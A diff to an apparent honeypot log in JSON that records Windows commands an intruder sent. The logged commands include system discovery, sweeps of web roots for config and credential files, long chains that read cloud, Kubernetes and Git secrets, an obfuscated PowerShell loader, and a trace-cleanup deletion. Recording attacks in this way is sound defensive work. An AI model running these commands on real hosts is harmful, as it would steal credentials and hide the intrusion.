@@ -959,7 +959,16 @@
     {
       "command": "(whoami) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
-      "times_seen": 31,
+      "times_seen": 38,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(wmic logicaldisk get name) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "discovery",
+      "times_seen": 11,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1020,15 +1029,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(wmic logicaldisk get name) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "discovery",
-      "times_seen": 9,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
       "command": "powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command \"$tag='NEMGUARD-\u003cid\u003e';$b='\u003cbase64 blob\u003e';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-\u003cid\u003e');$held=$mx.WaitOne(0);if(!$held){$mx.Dispose();exit};try{iex $s}finally{try{$mx.ReleaseMutex()}catch{};$mx.Dispose()}\"",
       "category": "other",
       "times_seen": 9,
@@ -1049,7 +1049,7 @@
     {
       "command": "(dir /s /b /a-d \"C:\\nginx\\html\" 2\u003enul | findstr /i /v /c:\"\\sql\" /c:\"\\iso\" /c:\"\\media\" /c:\"\\backup\" /c:\"\\installer\" /c:\"\\node_modules\" /c:\"\\cache\") \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
-      "times_seen": 5,
+      "times_seen": 6,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
@@ -1057,6 +1057,33 @@
     },
     {
       "command": "(dir /s /b /a-d C:\\inetpub\\temp\\appPools\\*.config 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "discovery",
+      "times_seen": 6,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(echo KH-APPPPOOLS \u0026 dir /b C:\\inetpub\\temp\\appPools 2\u003enul \u0026 echo KH-VHOSTS \u0026 dir /ad /b \"C:\\inetpub\\vhosts\" 2\u003enul \u0026 dir /ad /b \"C:\\vhosts\" 2\u003enul \u0026 dir /ad /b \"D:\\inetpub\\vhosts\" 2\u003enul \u0026 dir /ad /b \"D:\\vhosts\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "discovery",
+      "times_seen": 5,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for %d in (C:) do @(echo KH-DRIVE:%d \u0026 dir /ad /b %d\\ 2\u003enul \u0026 echo KH-LOOSE:%d \u0026 dir /b /a-d %d\\ 2\u003enul)) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "discovery",
+      "times_seen": 5,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(powershell -NoP -NonI -c \"Add-Type -A System.Web; [System.Web.HttpRuntime]::AppDomainAppPath\") \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "discovery",
       "times_seen": 5,
       "distinct_sources": 1,
@@ -1074,8 +1101,8 @@
       "answered_by": "canned"
     },
     {
-      "command": "(echo KH-APPPPOOLS \u0026 dir /b C:\\inetpub\\temp\\appPools 2\u003enul \u0026 echo KH-VHOSTS \u0026 dir /ad /b \"C:\\inetpub\\vhosts\" 2\u003enul \u0026 dir /ad /b \"C:\\vhosts\" 2\u003enul \u0026 dir /ad /b \"D:\\inetpub\\vhosts\" 2\u003enul \u0026 dir /ad /b \"D:\\vhosts\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "discovery",
+      "command": "(dir /s /b /a-d \"C:\\Apache24\\htdocs\\*.env\" \"C:\\Apache24\\htdocs\\.env.*\" \"C:\\Apache24\\htdocs\\web.config\" \"C:\\Apache24\\htdocs\\appsettings*.json\" \"C:\\Apache24\\htdocs\\secrets.json\" \"C:\\Apache24\\htdocs\\wp-config.php\" \"C:\\Apache24\\htdocs\\config.php\" \"C:\\Apache24\\htdocs\\configuration.php\" \"C:\\Apache24\\htdocs\\database.php\" \"C:\\Apache24\\htdocs\\settings.py\" \"C:\\Apache24\\htdocs\\docker-compose.yml\" \"C:\\Apache24\\htdocs\\docker-compose.yaml\" \"C:\\Apache24\\htdocs\\.git-credentials\" \"C:\\Apache24\\htdocs\\_netrc\" \"C:\\Apache24\\htdocs\\.npmrc\" \"C:\\Apache24\\htdocs\\.pypirc\" \"C:\\Apache24\\htdocs\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "credential access",
       "times_seen": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
@@ -1083,8 +1110,8 @@
       "answered_by": "canned"
     },
     {
-      "command": "(for %d in (C:) do @(echo KH-DRIVE:%d \u0026 dir /ad /b %d\\ 2\u003enul \u0026 echo KH-LOOSE:%d \u0026 dir /b /a-d %d\\ 2\u003enul)) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "discovery",
+      "command": "(dir /s /b /a-d \"C:\\inetpub\\wwwroot\\*.env\" \"C:\\inetpub\\wwwroot\\.env.*\" \"C:\\inetpub\\wwwroot\\web.config\" \"C:\\inetpub\\wwwroot\\appsettings*.json\" \"C:\\inetpub\\wwwroot\\secrets.json\" \"C:\\inetpub\\wwwroot\\wp-config.php\" \"C:\\inetpub\\wwwroot\\config.php\" \"C:\\inetpub\\wwwroot\\configuration.php\" \"C:\\inetpub\\wwwroot\\database.php\" \"C:\\inetpub\\wwwroot\\settings.py\" \"C:\\inetpub\\wwwroot\\docker-compose.yml\" \"C:\\inetpub\\wwwroot\\docker-compose.yaml\" \"C:\\inetpub\\wwwroot\\.git-credentials\" \"C:\\inetpub\\wwwroot\\_netrc\" \"C:\\inetpub\\wwwroot\\.npmrc\" \"C:\\inetpub\\wwwroot\\.pypirc\" \"C:\\inetpub\\wwwroot\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "credential access",
       "times_seen": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
@@ -1092,8 +1119,26 @@
       "answered_by": "canned"
     },
     {
-      "command": "(powershell -NoP -NonI -c \"Add-Type -A System.Web; [System.Web.HttpRuntime]::AppDomainAppPath\") \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "discovery",
+      "command": "(dir /s /b /a-d \"C:\\wamp64\\www\\*.env\" \"C:\\wamp64\\www\\.env.*\" \"C:\\wamp64\\www\\web.config\" \"C:\\wamp64\\www\\appsettings*.json\" \"C:\\wamp64\\www\\secrets.json\" \"C:\\wamp64\\www\\wp-config.php\" \"C:\\wamp64\\www\\config.php\" \"C:\\wamp64\\www\\configuration.php\" \"C:\\wamp64\\www\\database.php\" \"C:\\wamp64\\www\\settings.py\" \"C:\\wamp64\\www\\docker-compose.yml\" \"C:\\wamp64\\www\\docker-compose.yaml\" \"C:\\wamp64\\www\\.git-credentials\" \"C:\\wamp64\\www\\_netrc\" \"C:\\wamp64\\www\\.npmrc\" \"C:\\wamp64\\www\\.pypirc\" \"C:\\wamp64\\www\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(dir /s /b /a-d \"C:\\wamp\\www\\*.env\" \"C:\\wamp\\www\\.env.*\" \"C:\\wamp\\www\\web.config\" \"C:\\wamp\\www\\appsettings*.json\" \"C:\\wamp\\www\\secrets.json\" \"C:\\wamp\\www\\wp-config.php\" \"C:\\wamp\\www\\config.php\" \"C:\\wamp\\www\\configuration.php\" \"C:\\wamp\\www\\database.php\" \"C:\\wamp\\www\\settings.py\" \"C:\\wamp\\www\\docker-compose.yml\" \"C:\\wamp\\www\\docker-compose.yaml\" \"C:\\wamp\\www\\.git-credentials\" \"C:\\wamp\\www\\_netrc\" \"C:\\wamp\\www\\.npmrc\" \"C:\\wamp\\www\\.pypirc\" \"C:\\wamp\\www\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(dir /s /b /a-d \"C:\\xampp\\htdocs\\*.env\" \"C:\\xampp\\htdocs\\.env.*\" \"C:\\xampp\\htdocs\\web.config\" \"C:\\xampp\\htdocs\\appsettings*.json\" \"C:\\xampp\\htdocs\\secrets.json\" \"C:\\xampp\\htdocs\\wp-config.php\" \"C:\\xampp\\htdocs\\config.php\" \"C:\\xampp\\htdocs\\configuration.php\" \"C:\\xampp\\htdocs\\database.php\" \"C:\\xampp\\htdocs\\settings.py\" \"C:\\xampp\\htdocs\\docker-compose.yml\" \"C:\\xampp\\htdocs\\docker-compose.yaml\" \"C:\\xampp\\htdocs\\.git-credentials\" \"C:\\xampp\\htdocs\\_netrc\" \"C:\\xampp\\htdocs\\.npmrc\" \"C:\\xampp\\htdocs\\.pypirc\" \"C:\\xampp\\htdocs\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "credential access",
       "times_seen": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
@@ -1116,51 +1161,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-13",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(dir /s /b /a-d \"C:\\Apache24\\htdocs\\*.env\" \"C:\\Apache24\\htdocs\\.env.*\" \"C:\\Apache24\\htdocs\\web.config\" \"C:\\Apache24\\htdocs\\appsettings*.json\" \"C:\\Apache24\\htdocs\\secrets.json\" \"C:\\Apache24\\htdocs\\wp-config.php\" \"C:\\Apache24\\htdocs\\config.php\" \"C:\\Apache24\\htdocs\\configuration.php\" \"C:\\Apache24\\htdocs\\database.php\" \"C:\\Apache24\\htdocs\\settings.py\" \"C:\\Apache24\\htdocs\\docker-compose.yml\" \"C:\\Apache24\\htdocs\\docker-compose.yaml\" \"C:\\Apache24\\htdocs\\.git-credentials\" \"C:\\Apache24\\htdocs\\_netrc\" \"C:\\Apache24\\htdocs\\.npmrc\" \"C:\\Apache24\\htdocs\\.pypirc\" \"C:\\Apache24\\htdocs\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "credential access",
-      "times_seen": 3,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(dir /s /b /a-d \"C:\\inetpub\\wwwroot\\*.env\" \"C:\\inetpub\\wwwroot\\.env.*\" \"C:\\inetpub\\wwwroot\\web.config\" \"C:\\inetpub\\wwwroot\\appsettings*.json\" \"C:\\inetpub\\wwwroot\\secrets.json\" \"C:\\inetpub\\wwwroot\\wp-config.php\" \"C:\\inetpub\\wwwroot\\config.php\" \"C:\\inetpub\\wwwroot\\configuration.php\" \"C:\\inetpub\\wwwroot\\database.php\" \"C:\\inetpub\\wwwroot\\settings.py\" \"C:\\inetpub\\wwwroot\\docker-compose.yml\" \"C:\\inetpub\\wwwroot\\docker-compose.yaml\" \"C:\\inetpub\\wwwroot\\.git-credentials\" \"C:\\inetpub\\wwwroot\\_netrc\" \"C:\\inetpub\\wwwroot\\.npmrc\" \"C:\\inetpub\\wwwroot\\.pypirc\" \"C:\\inetpub\\wwwroot\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "credential access",
-      "times_seen": 3,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(dir /s /b /a-d \"C:\\wamp64\\www\\*.env\" \"C:\\wamp64\\www\\.env.*\" \"C:\\wamp64\\www\\web.config\" \"C:\\wamp64\\www\\appsettings*.json\" \"C:\\wamp64\\www\\secrets.json\" \"C:\\wamp64\\www\\wp-config.php\" \"C:\\wamp64\\www\\config.php\" \"C:\\wamp64\\www\\configuration.php\" \"C:\\wamp64\\www\\database.php\" \"C:\\wamp64\\www\\settings.py\" \"C:\\wamp64\\www\\docker-compose.yml\" \"C:\\wamp64\\www\\docker-compose.yaml\" \"C:\\wamp64\\www\\.git-credentials\" \"C:\\wamp64\\www\\_netrc\" \"C:\\wamp64\\www\\.npmrc\" \"C:\\wamp64\\www\\.pypirc\" \"C:\\wamp64\\www\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "credential access",
-      "times_seen": 3,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(dir /s /b /a-d \"C:\\wamp\\www\\*.env\" \"C:\\wamp\\www\\.env.*\" \"C:\\wamp\\www\\web.config\" \"C:\\wamp\\www\\appsettings*.json\" \"C:\\wamp\\www\\secrets.json\" \"C:\\wamp\\www\\wp-config.php\" \"C:\\wamp\\www\\config.php\" \"C:\\wamp\\www\\configuration.php\" \"C:\\wamp\\www\\database.php\" \"C:\\wamp\\www\\settings.py\" \"C:\\wamp\\www\\docker-compose.yml\" \"C:\\wamp\\www\\docker-compose.yaml\" \"C:\\wamp\\www\\.git-credentials\" \"C:\\wamp\\www\\_netrc\" \"C:\\wamp\\www\\.npmrc\" \"C:\\wamp\\www\\.pypirc\" \"C:\\wamp\\www\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "credential access",
-      "times_seen": 3,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(dir /s /b /a-d \"C:\\xampp\\htdocs\\*.env\" \"C:\\xampp\\htdocs\\.env.*\" \"C:\\xampp\\htdocs\\web.config\" \"C:\\xampp\\htdocs\\appsettings*.json\" \"C:\\xampp\\htdocs\\secrets.json\" \"C:\\xampp\\htdocs\\wp-config.php\" \"C:\\xampp\\htdocs\\config.php\" \"C:\\xampp\\htdocs\\configuration.php\" \"C:\\xampp\\htdocs\\database.php\" \"C:\\xampp\\htdocs\\settings.py\" \"C:\\xampp\\htdocs\\docker-compose.yml\" \"C:\\xampp\\htdocs\\docker-compose.yaml\" \"C:\\xampp\\htdocs\\.git-credentials\" \"C:\\xampp\\htdocs\\_netrc\" \"C:\\xampp\\htdocs\\.npmrc\" \"C:\\xampp\\htdocs\\.pypirc\" \"C:\\xampp\\htdocs\\credentials\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
-      "category": "credential access",
-      "times_seen": 3,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-14",
       "answered_by": "canned"
     },
     {
@@ -1281,6 +1281,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(cmd /c del /f /q %TEMP%\\kh_o* %TEMP%\\kh_e* %TEMP%\\kh_b* 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
       "command": "(echo ===FILE:C:\\Apache24\\htdocs\\web.config=== \u0026 type \"C:\\Apache24\\htdocs\\web.config\" 2\u003enul \u0026 echo ===FILE:C:\\inetpub\\wwwroot\\web.config=== \u0026 type \"C:\\inetpub\\wwwroot\\web.config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config=== \u0026 type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\" 2\u003enul \u0026 echo ===FILE:C:\\inetpub\\history\\*\\applicationHost.config=== \u0026 type \"C:\\inetpub\\history\\*\\applicationHost.config\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\Panther\\Unattend.xml=== \u0026 type \"C:\\Windows\\Panther\\Unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\Panther\\Unattended.xml=== \u0026 type \"C:\\Windows\\Panther\\Unattended.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\sysprep\\unattend.xml=== \u0026 type \"C:\\Windows\\System32\\sysprep\\unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\System32\\sysprep\\sysprep.xml=== \u0026 type \"C:\\Windows\\System32\\sysprep\\sysprep.xml\" 2\u003enul \u0026 echo ===FILE:C:\\unattend.xml=== \u0026 type \"C:\\unattend.xml\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.aws\\credentials=== \u0026 type \"C:\\Users\\*\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\.aws\\config=== \u0026 type \"C:\\Users\\*\\.aws\\config\" 2\u003enul \u0026 echo ===FILE:C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
       "category": "credential access",
       "times_seen": 1,
@@ -1300,6 +1309,15 @@
     },
     {
       "command": "(echo ===FILE:C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials=== \u0026 type \"C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials=== \u0026 type \"C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials\" 2\u003enul \u0026 echo ===FILE:C:\\Windows\\ServiceProfiles\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt=== \u0026 type \"C:\\Windows\\ServiceProfiles\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo ===FILE:C:\\Program Files ^(x86^)\\Plesk\\admin\\conf\\php.ini=== \u0026 type \"C:\\Program Files (x86)\\Plesk\\admin\\conf\\php.ini\" 2\u003enul \u0026 echo ===FILE:C:\\ProgramData\\Docker\\config.json=== \u0026 type \"C:\\ProgramData\\Docker\\config.json\" 2\u003enul) \u003e %TEMP%\\kh_o\u003cid\u003e 2\u003e %TEMP%\\kh_e\u003cid\u003e \u0026 echo KH-END\u003e\u003e%TEMP%\\kh_o\u003cid\u003e",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(echo KH-FILE:C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config \u0026 type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\" 2\u003enul \u0026 echo KH-FILE:C:\\inetpub\\history\\*\\applicationHost.config \u0026 type \"C:\\inetpub\\history\\*\\applicationHost.config\" 2\u003enul \u0026 echo KH-FILE:C:\\Windows\\Panther\\Unattend.xml \u0026 type \"C:\\Windows\\Panther\\Unattend.xml\" 2\u003enul \u0026 echo KH-FILE:C:\\Windows\\Panther\\Unattended.xml \u0026 type \"C:\\Windows\\Panther\\Unattended.xml\" 2\u003enul \u0026 echo KH-FILE:C:\\Windows\\System32\\sysprep\\unattend.xml \u0026 type \"C:\\Windows\\System32\\sysprep\\unattend.xml\" 2\u003enul \u0026 echo KH-FILE:C:\\Windows\\System32\\sysprep\\sysprep.xml \u0026 type \"C:\\Windows\\System32\\sysprep\\sysprep.xml\" 2\u003enul \u0026 echo KH-FILE:C:\\unattend.xml \u0026 type \"C:\\unattend.xml\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\.aws\\credentials \u0026 type \"C:\\Users\\*\\.aws\\credentials\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\.aws\\config \u0026 type \"C:\\Users\\*\\.aws\\config\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt \u0026 type \"C:\\Users\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\.docker\\config.json \u0026 type \"C:\\Users\\*\\.docker\\config.json\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\.azure\\accessTokens.json \u0026 type \"C:\\Users\\*\\.azure\\accessTokens.json\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\.azure\\azureProfile.json \u0026 type \"C:\\Users\\*\\.azure\\azureProfile.json\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\.config\\gcloud\\application_default_credentials.json \u0026 type \"C:\\Users\\*\\.config\\gcloud\\application_default_credentials.json\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\.kube\\config \u0026 type \"C:\\Users\\*\\.kube\\config\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\.git-credentials \u0026 type \"C:\\Users\\*\\.git-credentials\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\_netrc \u0026 type \"C:\\Users\\*\\_netrc\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\.npmrc \u0026 type \"C:\\Users\\*\\.npmrc\" 2\u003enul \u0026 echo KH-FILE:C:\\Users\\*\\.pypirc \u0026 type \"C:\\Users\\*\\.pypirc\" 2\u003enul \u0026 echo KH-FILE:C:\\Windows\\System32\\config\\systemprofile\\.aws\\credentials \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\.aws\\credentials\" 2\u003enul \u0026 echo KH-FILE:C:\\Windows\\System32\\config\\systemprofile\\.aws\\config \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\.aws\\config\" 2\u003enul \u0026 echo KH-FILE:C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 echo KH-FILE:C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials \u0026 type \"C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials\" 2\u003enul \u0026 echo KH-FILE:C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials \u0026 type \"C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials\" 2\u003enul \u0026 echo KH-FILE:C:\\Windows\\ServiceProfiles\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt \u0026 type \"C:\\Windows\\ServiceProfiles\\*\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" 2\u003enul \u0026 …",
       "category": "credential access",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -1369,13 +1387,22 @@
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
       "answered_by": "canned"
+    },
+    {
+      "command": "(whoami \u0026 hostname) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-14",
+      "last_seen": "2026-12-14",
+      "answered_by": "canned"
     }
   ],
   "secret_files_targeted": [
     {
       "path": "C:\\Users\\*\\.aws\\config",
       "kind": "cloud credentials",
-      "times_requested": 10,
+      "times_requested": 12,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1383,7 +1410,7 @@
     {
       "path": "C:\\Users\\*\\.aws\\credentials",
       "kind": "cloud credentials",
-      "times_requested": 10,
+      "times_requested": 12,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1391,7 +1418,7 @@
     {
       "path": "C:\\Users\\*\\.azure\\accessTokens.json",
       "kind": "cloud credentials",
-      "times_requested": 10,
+      "times_requested": 12,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1399,7 +1426,7 @@
     {
       "path": "C:\\Users\\*\\.azure\\azureProfile.json",
       "kind": "cloud credentials",
-      "times_requested": 10,
+      "times_requested": 12,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1407,7 +1434,7 @@
     {
       "path": "C:\\Users\\*\\.config\\gcloud\\application_default_credentials.json",
       "kind": "cloud credentials",
-      "times_requested": 10,
+      "times_requested": 12,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1415,7 +1442,7 @@
     {
       "path": "C:\\Users\\*\\.kube\\config",
       "kind": "cloud credentials",
-      "times_requested": 10,
+      "times_requested": 12,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1423,7 +1450,7 @@
     {
       "path": "C:\\Windows\\ServiceProfiles\\*\\.aws\\credentials",
       "kind": "cloud credentials",
-      "times_requested": 10,
+      "times_requested": 12,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1431,7 +1458,7 @@
     {
       "path": "C:\\Windows\\SysWOW64\\config\\systemprofile\\.aws\\credentials",
       "kind": "cloud credentials",
-      "times_requested": 10,
+      "times_requested": 12,
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14"
@@ -1439,7 +1466,7 @@
     {
       "path": "C:\\Windows\\System32\\config\\systemprofile\\.aws\\config",
